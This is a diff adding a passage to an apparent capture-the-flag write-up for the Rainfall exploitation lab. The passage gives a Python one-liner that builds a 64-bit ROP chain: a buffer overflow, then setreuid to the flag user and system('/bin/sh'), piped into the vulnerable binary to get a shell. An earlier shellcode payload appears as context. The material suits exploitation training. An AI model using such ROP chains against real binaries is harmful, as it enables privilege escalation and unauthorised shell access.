@@ -131,6 +131,27 @@ payload =  filler + retaddr + sled + sc + b"\n"
 sys.stdout.buffer.write(payload)
 ```
 
+Simpler method with ROP chain that we used from level03 and above:
+
+```shell
+level00@rainfall:~$ python3 -c '
+import sys, struct
+p64 = lambda x: struct.pack("<Q", x)
+
+payload  = b"A" * 88
+payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
+payload += p64(1017)             # uid de flag00
+payload += p64(0x7ffff7d10b7d)   # pop rsi ; ret
+payload += p64(1017)             # uid de flag00
+payload += p64(0x7ffff7d27370)   # setreuid
+payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
+payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
+payload += p64(0x7ffff7c58750)   # system
+sys.stdout.buffer.write(payload)' > /tmp/test
+
+(cat /tmp/test ; cat) | ./case
+```
+
 ```shell
 (python3 prog.py; cat) | ./case
 ...
